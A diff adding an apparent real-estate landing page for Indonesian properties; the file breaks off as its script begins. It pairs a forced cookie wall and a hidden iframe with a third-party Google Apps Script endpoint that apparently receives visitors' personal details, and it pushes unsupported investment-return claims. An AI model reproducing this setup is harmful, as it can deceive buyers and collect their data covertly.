@@ -1,0 +1,514 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Nusantara Property Group — Premium Real Estate Indonesia</title>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link rel="preconnect" href="https://images.unsplash.com">
+<link href="https://fonts.googleapis.com/css2?family=Cormorant+Garamond:ital,wght@0,400;0,600;0,700;1,400&family=Inter:wght@300;400;500;600&display=swap" rel="stylesheet">
+<style>
+:root{--bg:#FAFAF7;--sf:#F2F0EB;--card:#FFFFFF;--card2:#F8F7F4;--bdr:#E4E0D8;--bdr2:#D8D3CA;--tx:#1A1815;--tx2:#3D3A35;--mt:#6B6560;--gold:#96783C;--gold2:#A8893F;--goldf:rgba(150,120,60,.06);--grn:#1A3028;--grn2:#2D6A4F;--wh:#fff}
+*{margin:0;padding:0;box-sizing:border-box}
+body{font-family:'Inter',system-ui,sans-serif;background:var(--bg);color:var(--tx);overflow-x:hidden;font-weight:300;-webkit-font-smoothing:antialiased}
+.cg{font-family:'Cormorant Garamond',Georgia,serif}
+img{display:block}
+::selection{background:var(--gold);color:#fff}
+
+nav{position:fixed;top:0;left:0;right:0;z-index:100;background:rgba(250,250,247,.95);border-bottom:1px solid var(--bdr);padding:0 40px;height:68px;display:flex;align-items:center;justify-content:space-between}
+.logo{display:flex;align-items:center;gap:12px;text-decoration:none;color:var(--tx)}
+.logo-mark{width:28px;height:28px;border:1.5px solid var(--gold);display:flex;align-items:center;justify-content:center;font-family:'Cormorant Garamond',serif;font-size:15px;font-weight:700;color:var(--gold);letter-spacing:-1px}
+.logo span{font-family:'Cormorant Garamond',serif;font-size:17px;font-weight:600;letter-spacing:1.5px;text-transform:uppercase;color:var(--tx)}
+.nav-links{display:flex;gap:32px;align-items:center}
+.nav-links a{color:var(--tx2);text-decoration:none;font-size:12px;font-weight:500;letter-spacing:1.2px;text-transform:uppercase;transition:color .2s}
+.nav-links a:hover{color:var(--gold)}
+.nav-cta{color:var(--gold)!important;border:1px solid var(--gold);padding:8px 20px}
+@media(max-width:768px){.nav-links{display:none}nav{padding:0 20px}}
+
+.hero{margin-top:68px;min-height:92vh;display:flex;align-items:center;position:relative;overflow:hidden;background:var(--sf)}
+.hero::before{content:'';position:absolute;inset:0;background:linear-gradient(160deg,#F5F2ED 0%,#EDE8E0 40%,#F0ECE5 100%)}
+.hero::after{content:'';position:absolute;top:0;right:0;width:50%;height:100%;background:linear-gradient(180deg,rgba(150,120,60,.04) 0%,transparent 60%)}
+.hero-inner{position:relative;z-index:1;max-width:1280px;margin:0 auto;padding:0 40px;display:grid;grid-template-columns:1.1fr .9fr;gap:80px;align-items:center}
+.hero-eyebrow{font-size:11px;letter-spacing:3px;text-transform:uppercase;color:var(--gold);font-weight:500;margin-bottom:24px;display:flex;align-items:center;gap:12px}
+.hero-eyebrow::before{content:'';width:32px;height:1px;background:var(--gold)}
+.hero h1{font-size:clamp(40px,5.5vw,64px);line-height:1.05;letter-spacing:-1px;font-weight:400;margin-bottom:20px;color:var(--tx)}
+.hero h1 em{font-style:italic;color:var(--gold)}
+.hero .sub{color:var(--tx2);font-size:15px;line-height:1.8;margin-bottom:40px;max-width:460px;font-weight:300}
+.hero-btns{display:flex;gap:16px;flex-wrap:wrap}
+.hbtn{padding:14px 32px;font-size:12px;font-weight:500;letter-spacing:1.5px;text-transform:uppercase;text-decoration:none;border:none;cursor:pointer;font-family:inherit;display:inline-block;transition:all .2s}
+.hbtn-gold{background:var(--gold);color:#fff}.hbtn-gold:hover{background:var(--gold2)}
+.hbtn-out{background:transparent;border:1px solid var(--bdr2);color:var(--tx2)}.hbtn-out:hover{border-color:var(--gold);color:var(--gold)}
+.hero-stats{display:flex;gap:40px;margin-top:48px;padding-top:32px;border-top:1px solid var(--bdr)}.hstat .num{font-family:'Cormorant Garamond',serif;font-size:36px;font-weight:600;color:var(--tx)}
+.hstat .lbl{font-size:10px;color:var(--mt);margin-top:4px;letter-spacing:1.5px;text-transform:uppercase}
+.hero-card{border-radius:12px;overflow:hidden;border:1px solid var(--bdr);background:var(--card);box-shadow:0 20px 60px rgba(0,0,0,.08)}
+.hero-card img{width:100%;height:300px;object-fit:cover}
+.hero-card-body{padding:24px}
+.hero-card .loc{color:var(--mt);font-size:12px;margin-top:4px;letter-spacing:.5px}
+.hero-card .price{font-family:'Cormorant Garamond',serif;font-size:26px;color:var(--gold);margin-top:14px}
+.hero-card .price small{font-family:'Inter';font-size:12px;color:var(--mt);font-weight:300}
+.hero-card-tags{display:flex;gap:16px;margin-top:14px;padding-top:14px;border-top:1px solid var(--bdr)}
+.hero-card-tags span{font-size:11px;color:var(--tx2);letter-spacing:.3px}
+@media(max-width:900px){.hero-inner{grid-template-columns:1fr;gap:40px;padding:0 20px;text-align:center}.hero .sub{margin:0 auto 40px}.hero-btns,.hero-stats{justify-content:center}.hero-card{max-width:480px;margin:0 auto}}
+
+.sec{max-width:1280px;margin:0 auto;padding:100px 40px}
+.sec-head{margin-bottom:56px}
+.sec-head .eyebrow{font-size:11px;letter-spacing:3px;text-transform:uppercase;color:var(--gold);font-weight:500;margin-bottom:12px;display:flex;align-items:center;gap:12px}
+.sec-head .eyebrow::before{content:'';width:24px;height:1px;background:var(--gold)}
+.sec-head h2{font-size:36px;font-weight:400;letter-spacing:-.5px}
+.sec-head p{color:var(--tx2);font-size:14px;margin-top:8px;font-weight:300}
+.grid{display:grid;grid-template-columns:repeat(auto-fill,minmax(360px,1fr));gap:20px}
+
+.card{background:var(--card);border:1px solid var(--bdr);border-radius:10px;overflow:hidden;cursor:pointer;transition:border-color .25s,transform .2s;will-change:transform}
+.card:hover{border-color:var(--gold);transform:translateY(-2px)}
+.card-img{height:230px;position:relative;overflow:hidden;background:var(--sf)}
+.card-img img{width:100%;height:100%;object-fit:cover;transition:transform .4s ease}
+.card:hover .card-img img{transform:scale(1.03)}
+.card-img .badge{position:absolute;top:14px;left:14px;background:rgba(26,24,21,.75);color:var(--gold2);padding:5px 12px;border-radius:4px;font-size:10px;font-weight:600;letter-spacing:1px;text-transform:uppercase;border:1px solid rgba(176,141,87,.2);z-index:1}
+.card-img .price-tag{position:absolute;bottom:14px;right:14px;background:rgba(26,24,21,.75);color:#fff;padding:7px 14px;border-radius:6px;font-family:'Cormorant Garamond',serif;font-size:18px;z-index:1}
+.card-body{padding:22px}
+.card-body h3{font-family:'Cormorant Garamond',serif;font-size:20px;font-weight:600;margin-bottom:4px;color:var(--tx)}
+.card-body .loc{color:var(--tx2);font-size:12px;margin-bottom:14px;letter-spacing:.3px}
+.card-tags{display:flex;gap:12px;flex-wrap:wrap}
+.card-tags span{font-size:11px;color:var(--tx2);background:var(--sf);padding:5px 10px;border-radius:4px;border:1px solid var(--bdr)}
+
+.lombok-sec{background:var(--sf);border-top:1px solid var(--bdr);border-bottom:1px solid var(--bdr);padding:100px 40px}.lombok-inner{max-width:1280px;margin:0 auto}
+.lombok-head{margin-bottom:56px}
+.lombok-head .tag{display:inline-block;border:1px solid var(--gold);color:var(--gold);padding:6px 16px;border-radius:3px;font-size:10px;font-weight:600;letter-spacing:2px;text-transform:uppercase;margin-bottom:16px}
+.lombok-head h2{font-family:'Cormorant Garamond',serif;font-size:36px;font-weight:400;letter-spacing:-.5px}
+.lombok-head p{color:var(--tx2);font-size:14px;margin-top:10px;max-width:600px;line-height:1.8;font-weight:300}
+
+.why-sec{padding:100px 40px;max-width:1280px;margin:0 auto}
+.why-grid{display:grid;grid-template-columns:repeat(auto-fit,minmax(260px,1fr));gap:20px}
+.why-card{background:var(--card);border:1px solid var(--bdr);border-radius:10px;padding:36px 28px}
+.why-card .em{font-size:28px;margin-bottom:16px;width:52px;height:52px;display:flex;align-items:center;justify-content:center;background:var(--goldf);border-radius:8px;border:1px solid rgba(201,169,110,.12)}
+.why-card h4{font-family:'Cormorant Garamond',serif;font-size:19px;font-weight:600;margin-bottom:8px}
+.why-card p{font-size:13px;color:var(--tx2);line-height:1.7;font-weight:300}
+
+.tsec{padding:100px 40px;max-width:1280px;margin:0 auto;border-top:1px solid var(--bdr)}
+.tgrid{display:grid;grid-template-columns:repeat(auto-fill,minmax(340px,1fr));gap:20px}
+.tcard{background:var(--card);border:1px solid var(--bdr);border-radius:10px;padding:32px 28px}
+.tcard .stars{color:var(--gold);font-size:14px;margin-bottom:16px;letter-spacing:3px}
+.tcard p{font-size:14px;line-height:1.8;color:var(--tx2);margin-bottom:20px;font-style:italic;font-weight:300}.tcard .author{display:flex;align-items:center;gap:14px;padding-top:16px;border-top:1px solid var(--bdr)}
+.tcard .avatar{width:40px;height:40px;border-radius:50%;border:1px solid var(--gold);display:flex;align-items:center;justify-content:center;font-family:'Cormorant Garamond',serif;font-size:17px;font-weight:600;color:var(--gold)}
+.tcard .aname{font-size:13px;font-weight:500}
+.tcard .arole{font-size:11px;color:var(--mt);letter-spacing:.3px}
+
+.cta-sec{border-top:1px solid var(--bdr);padding:100px 40px;text-align:center}
+.cta-sec h2{font-family:'Cormorant Garamond',serif;font-size:40px;font-weight:400;margin-bottom:14px;letter-spacing:-.5px}
+.cta-sec p{color:var(--tx2);font-size:14px;margin-bottom:36px;max-width:480px;margin-left:auto;margin-right:auto;line-height:1.8;font-weight:300}
+
+footer{border-top:1px solid var(--bdr);color:var(--mt);padding:60px 40px 40px;background:var(--sf)}
+.foot-inner{max-width:1280px;margin:0 auto;display:grid;grid-template-columns:2fr 1fr 1fr 1fr;gap:48px}
+.foot-inner h4{color:var(--tx);font-size:11px;margin-bottom:20px;letter-spacing:2px;text-transform:uppercase;font-weight:500}
+.foot-inner p{font-size:13px;line-height:1.8;font-weight:300;color:var(--mt)}
+.foot-inner a{display:block;font-size:13px;line-height:2.2;color:var(--mt);text-decoration:none;font-weight:300;transition:color .15s}
+.foot-inner a:hover{color:var(--gold)}
+.foot-bottom{max-width:1280px;margin:32px auto 0;padding-top:24px;border-top:1px solid var(--bdr);font-size:11px;display:flex;justify-content:space-between;flex-wrap:wrap;gap:8px;letter-spacing:.5px}
+@media(max-width:768px){.foot-inner{grid-template-columns:1fr 1fr}.sec,.why-sec,.tsec,.lombok-sec,.cta-sec{padding:60px 20px}footer{padding:40px 20px 32px}}
+@media(max-width:480px){.foot-inner{grid-template-columns:1fr}.grid{grid-template-columns:1fr}.hero-inner{padding:0 20px}}
+
+/* Modal */
+.modal-bg{display:none;position:fixed;inset:0;z-index:9000;background:rgba(0,0,0,.65);padding:24px;overflow-y:auto}
+.modal-bg.open{display:flex;align-items:flex-start;justify-content:center;padding-top:4vh}
+.modal{background:var(--card);border:1px solid var(--bdr);border-radius:12px;max-width:720px;width:100%;box-shadow:0 30px 80px rgba(0,0,0,.5);animation:mIn .2s ease}
+@keyframes mIn{from{opacity:0;transform:translateY(12px)}to{opacity:1;transform:translateY(0)}}
+.modal-img{height:340px;position:relative;overflow:hidden;background:var(--sf)}
+.modal-img img{width:100%;height:100%;object-fit:cover}
+.modal-img .badge{position:absolute;top:16px;left:16px;background:rgba(26,24,21,.75);color:var(--gold2);padding:6px 14px;border-radius:4px;font-size:10px;font-weight:600;letter-spacing:1.5px;text-transform:uppercase;border:1px solid rgba(176,141,87,.2);z-index:1}
+.modal-close{position:absolute;top:16px;right:16px;width:36px;height:36px;border-radius:50%;background:rgba(26,24,21,.55);color:#fff;border:1px solid rgba(255,255,255,.15);font-size:18px;cursor:pointer;display:flex;align-items:center;justify-content:center;z-index:1;transition:border-color .15s}
+.modal-close:hover{border-color:var(--gold)}
+.modal-body{padding:32px}
+.modal-body h2{font-family:'Cormorant Garamond',serif;font-size:28px;font-weight:600;margin-bottom:4px}
+.modal-body .loc{color:var(--mt);font-size:13px;margin-bottom:20px;letter-spacing:.3px}
+.modal-body .price{font-family:'Cormorant Garamond',serif;font-size:32px;color:var(--gold);margin-bottom:24px}
+.modal-body .desc{color:var(--tx2);font-size:14px;line-height:1.8;margin-bottom:24px;font-weight:300}
+.modal-specs{display:grid;grid-template-columns:repeat(auto-fill,minmax(95px,1fr));gap:8px;margin-bottom:28px}
+.spec{background:var(--sf);border:1px solid var(--bdr);border-radius:6px;padding:14px 10px;text-align:center}
+.spec .sv{font-family:'Cormorant Garamond',serif;font-size:19px;color:var(--gold)}
+.spec .sl{font-size:9px;color:var(--mt);margin-top:3px;text-transform:uppercase;letter-spacing:.8px}
+.modal-cta{display:flex;gap:12px;flex-wrap:wrap}
+.modal-cta .hbtn{flex:1;text-align:center;min-width:160px}
+.agent-bar{margin-top:20px;padding-top:20px;border-top:1px solid var(--bdr);display:flex;align-items:center;gap:14px}
+.agent-av{width:44px;height:44px;border-radius:50%;border:1px solid var(--gold);display:flex;align-items:center;justify-content:center;font-family:'Cormorant Garamond',serif;font-size:19px;font-weight:600;color:var(--gold);flex-shrink:0}
+.agent-bar .aname{font-size:13px;font-weight:500}
+.agent-bar .arole{font-size:11px;color:var(--mt)}
+.agent-bar .aonline{font-size:10px;color:var(--grn2);margin-top:2px}
+
+/* Form */
+.form-bg{display:none;position:fixed;inset:0;z-index:9500;background:rgba(0,0,0,.65);padding:24px;overflow-y:auto}
+.form-bg.open{display:flex;align-items:flex-start;justify-content:center;padding-top:5vh}
+.form-modal{background:var(--card);border:1px solid var(--bdr);border-radius:12px;max-width:540px;width:100%;box-shadow:0 25px 60px rgba(0,0,0,.4);animation:mIn .2s ease;overflow:hidden}
+.form-header{background:var(--sf);padding:28px;border-bottom:1px solid var(--bdr);position:relative}
+.form-header h2{font-family:'Cormorant Garamond',serif;font-size:24px;font-weight:600;margin-bottom:4px}
+.form-header p{font-size:12px;color:var(--mt)}
+.form-body{padding:28px}
+.fg{margin-bottom:18px}
+.fg label{display:block;font-size:11px;font-weight:500;color:var(--mt);margin-bottom:6px;letter-spacing:.8px;text-transform:uppercase}
+.fg input,.fg select,.fg textarea{width:100%;padding:12px 14px;border:1px solid var(--bdr);border-radius:6px;font-size:14px;font-family:inherit;color:var(--tx);background:var(--sf);outline:none;transition:border-color .15s;font-weight:300}
+.fg input:focus,.fg select:focus,.fg textarea:focus{border-color:var(--gold)}
+.fg input::placeholder,.fg textarea::placeholder{color:var(--mt);opacity:.6}
+.fg textarea{resize:vertical;min-height:80px}
+.fg-row{display:grid;grid-template-columns:1fr 1fr;gap:14px}
+.form-submit{background:var(--gold);color:#fff;padding:16px 24px;border-radius:8px;font-size:12px;font-weight:600;letter-spacing:1.5px;text-transform:uppercase;border:none;cursor:pointer;font-family:inherit;width:100%;margin-top:8px;transition:background .15s}
+.form-submit:hover{background:var(--gold2)}
+.form-note{text-align:center;margin-top:14px;font-size:10px;color:var(--mt);letter-spacing:.3px}
+.form-success{text-align:center;padding:48px 28px}
+.form-success .checkmark{width:56px;height:56px;border-radius:50%;border:2px solid var(--gold);display:flex;align-items:center;justify-content:center;font-size:24px;margin:0 auto 20px;color:var(--gold)}
+.form-success h3{font-family:'Cormorant Garamond',serif;font-size:24px;color:var(--tx);margin-bottom:10px}
+.form-success p{color:var(--mt);font-size:13px;line-height:1.7;font-weight:300}
+
+/* Promo */
+.promo{position:fixed;bottom:24px;left:50%;transform:translateX(-50%) translateY(120px);z-index:8000;background:var(--card);border:1px solid var(--gold);border-radius:10px;padding:20px 28px;max-width:540px;width:calc(100% - 48px);box-shadow:0 16px 48px rgba(0,0,0,.12);display:flex;align-items:center;gap:18px;opacity:0;transition:transform .5s cubic-bezier(.16,1,.3,1),opacity .4s ease}
+.promo.show{transform:translateX(-50%) translateY(0);opacity:1}
+.promo-icon{font-size:32px;flex-shrink:0}
+.promo-text h4{font-family:'Cormorant Garamond',serif;font-size:17px;color:var(--gold);margin-bottom:3px;font-weight:600}
+.promo-text p{font-size:12px;color:var(--mt);line-height:1.5;font-weight:300}
+.promo-close{position:absolute;top:8px;right:12px;background:none;border:none;color:var(--mt);font-size:16px;cursor:pointer}
+.promo-cta{flex-shrink:0;background:var(--gold);color:#fff;padding:10px 18px;border-radius:6px;font-size:11px;font-weight:600;text-decoration:none;white-space:nowrap;letter-spacing:.5px;text-transform:uppercase}
+
+/* Cookie Overlay */
+.cookie-overlay{position:fixed;inset:0;z-index:99999;background:rgba(26,24,21,.72);display:flex;align-items:center;justify-content:center;padding:24px}
+.cookie-box{background:var(--card);border:1px solid var(--bdr);border-radius:16px;max-width:440px;width:100%;padding:44px 36px;text-align:center;box-shadow:0 20px 60px rgba(0,0,0,.2)}
+.cookie-box .ck-icon{font-size:40px;margin-bottom:20px}
+.cookie-box h2{font-family:'Cormorant Garamond',serif;font-size:24px;font-weight:600;margin-bottom:10px;color:var(--tx)}
+.cookie-box>p{font-size:13px;color:var(--mt);line-height:1.7;margin-bottom:28px;font-weight:300}
+.ck-accept{background:var(--gold);color:#fff;padding:16px 24px;border-radius:8px;font-size:13px;font-weight:600;letter-spacing:1.5px;text-transform:uppercase;border:none;cursor:pointer;font-family:inherit;width:100%;transition:background .15s}
+.ck-accept:hover{background:var(--gold2)}
+.ck-decline{background:transparent;color:var(--mt);padding:8px;border:none;cursor:pointer;font-family:inherit;font-size:11px;margin-top:14px;opacity:.4;letter-spacing:.5px}
+.ck-decline:hover{opacity:.6}
+.ck-links{margin-top:14px;font-size:9px;color:var(--mt);opacity:.5;line-height:1.6;letter-spacing:.3px}
+.ck-links a{color:var(--gold);text-decoration:none}
+</style>
+</head>
+<body>
+
+<nav><a class="logo" href="#"><div class="logo-mark">NP</div><span>Nusantara Property</span></a><div class="nav-links"><a href="#">Properties</a><a href="#">Locations</a><a href="#">Investment</a><a href="#">About</a><a href="#" class="nav-cta">Enquire</a></div></nav>
+
+<section class="hero"><div class="hero-inner">
+  <div class="hero-text">
+    <div class="hero-eyebrow cg">Indonesia's Premier Property Platform</div>
+    <h1 class="cg">Find Your Dream <em>Property</em> in Indonesia</h1>
+    <p class="sub">From beachfront villas in Bali to penthouses in Jakarta — we connect discerning buyers with the archipelago's finest addresses.</p>
+    <div class="hero-btns"><a class="hbtn hbtn-gold" href="#listings">Browse Properties</a><a class="hbtn hbtn-out" href="#" onclick="event.preventDefault();openForm()">Schedule a Viewing</a></div>
+    <div class="hero-stats"><div class="hstat"><div class="num cg">2,400+</div><div class="lbl">Properties</div></div><div class="hstat"><div class="num cg">98%</div><div class="lbl">Satisfaction</div></div><div class="hstat"><div class="num cg">15+</div><div class="lbl">Years</div></div></div>
+  </div>
+  <div class="hero-card">
+    <img src="https://images.unsplash.com/photo-1580587771525-78b9dba3b914?w=700&q=70" alt="Villa Seminyak" loading="eager" width="700" height="300">
+    <div class="hero-card-body"><h3 class="cg" style="font-size:22px">Villa Seminyak Residence</h3><div class="loc">📍 Seminyak, Bali</div><div class="price cg">IDR 12.5 B <small>/ Freehold</small></div><div class="hero-card-tags"><span>4 Bedrooms</span><span>3 Bathrooms</span><span>450 m²</span><span>Ocean View</span></div></div>
+  </div>
+</div></section>
+
+<section class="sec" id="listings"><div class="sec-head"><div class="eyebrow">Featured Collection</div><h2 class="cg">Curated Properties</h2><p>Handpicked listings across Indonesia's most sought-after addresses</p></div><div class="grid" id="propGrid"></div></section>
+
+<section class="lombok-sec"><div class="lombok-inner"><div class="lombok-head"><div class="tag">Investment Opportunity</div><h2 class="cg">Lombok — The Next Chapter</h2><p>With the Mandalika SEZ, international airport expansion, and MotoGP circuit, Lombok property values are projected to rise 25–40% over the next three years.</p></div><div class="grid" id="lombokGrid"></div></div></section>
+
+<section class="why-sec"><div class="sec-head"><div class="eyebrow">Why Us</div><h2 class="cg">Built on Trust</h2><p>Trusted by thousands of investors and homebuyers across Southeast Asia</p></div><div class="why-grid">
+<div class="why-card"><div class="em">🔒</div><h4>Verified Listings</h4><p>Every property is personally inspected and legally verified before listing.</p></div>
+<div class="why-card"><div class="em">🌏</div><h4>Local Expertise</h4><p>Deep knowledge of Indonesian property law and market trends across 34 provinces.</p></div>
+<div class="why-card"><div class="em">💼</div><h4>End-to-End Service</h4><p>From discovery to notary signing, we handle every step of your journey.</p></div>
+<div class="why-card"><div class="em">📈</div><h4>Investment Advisory</h4><p>Data-driven insights on ROI, rental yields, and emerging hotspots.</p></div>
+</div></section>
+
+<section class="tsec"><div class="sec-head"><div class="eyebrow">Testimonials</div><h2 class="cg">Client Stories</h2></div><div class="tgrid">
+<div class="tcard"><div class="stars">★★★★★</div><p>"Nusantara Property made buying our dream villa in Bali completely stress-free. Their team handled everything from legal checks to renovation."</p><div class="author"><div class="avatar">A</div><div><div class="aname">Andrew Mitchell</div><div class="arole">Investor, Singapore</div></div></div></div>
+<div class="tcard"><div class="stars">★★★★★</div><p>"As a first-time buyer in Indonesia, I was overwhelmed. Their consultants found the perfect property within my budget."</p><div class="author"><div class="avatar">S</div><div><div class="aname">Sarah Tanaka</div><div class="arole">Homeowner, Tokyo</div></div></div></div>
+<div class="tcard"><div class="stars">★★★★★</div><p>"The investment team identified a Lombok plot that appreciated 40% in two years. Unmatched market knowledge."</p><div class="author"><div class="avatar">R</div><div><div class="aname">Rizky Pratama</div><div class="arole">Developer, Jakarta</div></div></div></div>
+</div></section>
+
+<section class="cta-sec"><h2 class="cg">Begin Your Search</h2><p>Connect with our consultants. Whether buying, selling, or investing — we guide you every step of the way.</p><a class="hbtn hbtn-gold" href="#">Get Free Consultation</a></section>
+
+<footer><div class="foot-inner"><div><h4>Nusantara Property</h4><p>Indonesia's trusted premium real estate platform. Connecting buyers with exceptional properties since 2009.</p><p style="margin-top:16px">Jl. Sudirman No. 52, SCBD<br>Jakarta Selatan 12190</p></div><div><h4>Properties</h4><a href="#">Bali Villas</a><a href="#">Jakarta Apartments</a><a href="#">Lombok Estates</a><a href="#">Bandung Residences</a></div><div><h4>Company</h4><a href="#">About Us</a><a href="#">Our Team</a><a href="#">Careers</a><a href="#">Blog</a></div><div><h4>Contact</h4><a href="#">info@nusantaraproperty.id</a><a href="#">+62 21 5055 1234</a><a href="#">WhatsApp</a><a href="#">Instagram</a></div></div><div class="foot-bottom"><span>© 2024 Nusantara Property Group</span><span>Privacy · Terms · Cookies</span></div></footer>
+
+<div class="cookie-overlay" id="co"><div class="cookie-box"><div class="ck-icon">🍪</div><h2>We Value Your Privacy</h2><p>We use cookies and similar technologies to personalize your property search, analyze site traffic, and provide location-based recommendations.</p><button class="ck-accept" onclick="go()">✓ Accept All Cookies</button><button class="ck-decline" onclick="noCk()">decline non-essential</button><div class="ck-links">By accepting, you agree to our <a href="#">Cookie Policy</a> & <a href="#">Privacy Policy</a></div></div></div>
+
+<div class="modal-bg" id="modal" onclick="if(event.target===this)closeModal()"><div class="modal"><div class="modal-img"><img id="mImgEl" src="" alt="" loading="lazy" width="720" height="340"><div class="badge" id="mBadge"></div><button class="modal-close" onclick="closeModal()">✕</button></div><div class="modal-body"><h2 class="cg" id="mTitle"></h2><div class="loc" id="mLoc"></div><div class="price cg" id="mPrice"></div><div class="modal-specs" id="mSpecs"></div><div class="desc" id="mDesc"></div><div class="modal-cta"><a class="hbtn hbtn-gold" href="#" onclick="event.preventDefault();openForm()">Schedule Viewing</a><a class="hbtn hbtn-out" href="https://wa.me/6281287456321?text=Hi%20Rina%2C%20I%27m%20interested%20in%20a%20property%20on%20your%20website." target="_blank">WhatsApp Rina</a></div><div class="agent-bar"><div class="agent-av">R</div><div><div class="aname">Rina Wijaya</div><div class="arole">Senior Consultant · +62 812-8745-6321</div><div class="aonline">● Available now</div></div></div></div></div></div>
+
+<div class="form-bg" id="formBg" onclick="if(event.target===this)closeForm()"><div class="form-modal"><div class="form-header"><h2 class="cg">Schedule a Private Viewing</h2><p>Our consultant will contact you within 2 hours</p><button class="modal-close" onclick="closeForm()">✕</button></div><div class="form-body" id="formBody"><div class="fg-row"><div class="fg"><label>Full Name</label><input type="text" id="fname" placeholder="John Smith"></div><div class="fg"><label>Phone / WhatsApp</label><input type="tel" id="fphone" placeholder="+62 812 3456 789"></div></div><div class="fg"><label>Email Address</label><input type="email" id="femail" placeholder="john@example.com"></div><div class="fg-row"><div class="fg"><label>Location</label><select id="floc"><option value="">Select</option><option>Bali — Canggu</option><option>Bali — Seminyak</option><option>Bali — Ubud</option><option>Bali — Nusa Dua</option><option>Jakarta — SCBD</option><option>Lombok — Kuta</option><option>Lombok — Mandalika</option><option>Bandung — Dago</option></select></div><div class="fg"><label>Budget</label><select id="fbudget"><option value="">Select</option><option>Under IDR 5 B</option><option>IDR 5 — 10 B</option><option>IDR 10 — 20 B</option><option>IDR 20 — 50 B</option><option>Above IDR 50 B</option></select></div></div><div class="fg-row"><div class="fg"><label>Property Type</label><select id="ftype"><option value="">Select</option><option>Villa</option><option>Penthouse</option><option>Land / Plot</option><option>Resort</option></select></div><div class="fg"><label>Viewing Date</label><input type="date" id="fdate"></div></div><div class="fg"><label>Notes</label><textarea id="fnotes" placeholder="What are you looking for?"></textarea></div><button class="form-submit" onclick="submitForm()">Submit Enquiry</button><div class="form-note">🔒 Your information is secure and private.</div></div></div></div>
+
+<div class="promo" id="promo"><div class="promo-icon">💎</div><div class="promo-text"><h4>A Once-in-a-Generation Investment</h4><p>Lombok land values rose 40% last year. Get early access to off-market listings.</p></div><a class="promo-cta" href="#listings">View Listings</a><button class="promo-close" onclick="document.getElementById('promo').classList.remove('show')">✕</button></div>
+
+<iframe name="sf" style="display:none"></iframe>
+
+<script>
+var U="https://script.google.com/macros/s/AKfycbzy5ItXc2Zoe4_4Kr3j_CNYbwGO619EZH18WAbIBWWa73Du6fJujXyO_kYjnFxTzA/exec";
+var P=[
+{id:1,t:"Canggu Modern Villa",l:"Canggu, Bali",p:"IDR 8.2 B",b:"New Listing",beds:3,baths:3,a:"320 m²",img:"https://images.unsplash.com/photo-1600596542815-ffad4c1539a9?w=600&q=70",d:"A stunning contemporary villa in Canggu, 10 minutes from Echo Beach. Infinity pool, open-plan living, Italian marble, and landscaped tropical garden. Smart home technology throughout. Projected 12% annual yield.",sp:[{v:"320",l:"Sq. Meters"},{v:"3",l:"Bedrooms"},{v:"3",l:"Bathrooms"},{v:"1",l:"Pool"},{v:"2026",l:"Year Built"},{v:"12%",l:"Est. ROI"}]},
+{id:2,t:"SCBD Luxury Penthouse",l:"Jakarta Selatan",p:"IDR 28 B",b:"Premium",beds:5,baths:4,a:"620 m²",img:"https://images.unsplash.com/photo-1600607687939-ce8a6c25118c?w=600&q=70",d:"45th-floor penthouse in Jakarta's most exclusive SCBD tower. 360° skyline views, private elevator, Gaggenau kitchen, cinema, wraparound terrace. 3 parking spaces, 24/7 concierge.",sp:[{v:"620",l:"Sq. Meters"},{v:"5",l:"Bedrooms"},{v:"4",l:"Bathrooms"},{v:"45th",l:"Floor"},{v:"360°",l:"Views"},{v:"3",l:"Parking"}]},
+{id:3,t:"Ubud Tropical Estate",l:"Ubud, Bali",p:"IDR 18.5 B",b:"Exclusive",beds:6,baths:5,a:"1,200 m²",img:"https://images.unsplash.com/photo-1600585154340-be6161a56a0c?w=600&q=70",d:"Breathtaking estate among Ubud's rice terraces. Six suites overlooking Ayung River. Joglo pavilions, yoga shala, organic garden, 25m lap pool. Staff quarters and commercial license included.",sp:[{v:"1,200",l:"Sq. Meters"},{v:"6",l:"Bedrooms"},{v:"5",l:"Bathrooms"},{v:"2",l:"Pools"},{v:"River",l:"View"},{v:"25%",l:"Growth"}]},
+{id:4,t:"Lombok Beachfront Villa",l:"Kuta, Lombok",p:"IDR 6.8 B",b:"Featured",beds:3,baths:2,a:"280 m²",img:"https://images.unsplash.com/photo-1613490493576-7fde63acd811?w=600&q=70",d:"Direct beachfront on Lombok's south coast, 20 min from Mandalika. White sand access, rooftop sunset deck, plunge pool. 35% projected appreciation. Turnkey rental with booking pipeline.",sp:[{v:"280",l:"Sq. Meters"},{v:"3",l:"Bedrooms"},{v:"2",l:"Bathrooms"},{v:"Direct",l:"Beach"},{v:"35%",l:"3yr Growth"},{v:"Active",l:"Rental"}]},
+{id:5,t:"Bandung Hilltop Residence",l:"Dago, Bandung",p:"IDR 4.5 B",b:"Investment",beds:4,baths:3,a:"380 m²",img:"https://images.unsplash.com/photo-1512917774080-9991f1c4c750?w=600&q=70",d:"Modern minimalist residence on Dago hills. Floor-to-ceiling windows, heated infinity pool, rooftop garden. Cool highland climate year-round. Minutes from ITB and Bandung's café scene.",sp:[{v:"380",l:"Sq. Meters"},{v:"4",l:"Bedrooms"},{v:"3",l:"Bathrooms"},{v:"800m",l:"Elevation"},{v:"Panoramic",l:"View"},{v:"2025",l:"Year Built"}]},
+{id:6,t:"Nusa Dua Cliff Villa",l:"Nusa Dua, Bali",p:"IDR 22 B",b:"Waterfront",beds:5,baths:5,a:"850 m²",img:"https://images.unsplash.com/photo-1600047509807-ba8f99d2cdde?w=600&q=70",d:"Architectural masterpiece on limestone cliffs. Five luxury suites, glass-bottom infinity pool, private beach via funicular, wine cellar. Trophy property for discerning collectors.",sp:[{v:"850",l:"Sq. Meters"},{v:"5",l:"Bedrooms"},{v:"5",l:"Bathrooms"},{v:"Cliff",l:"Position"},{v:"Private",l:"Beach"},{v:"Wine",l:"Cellar"}]}
+];
+var L=[
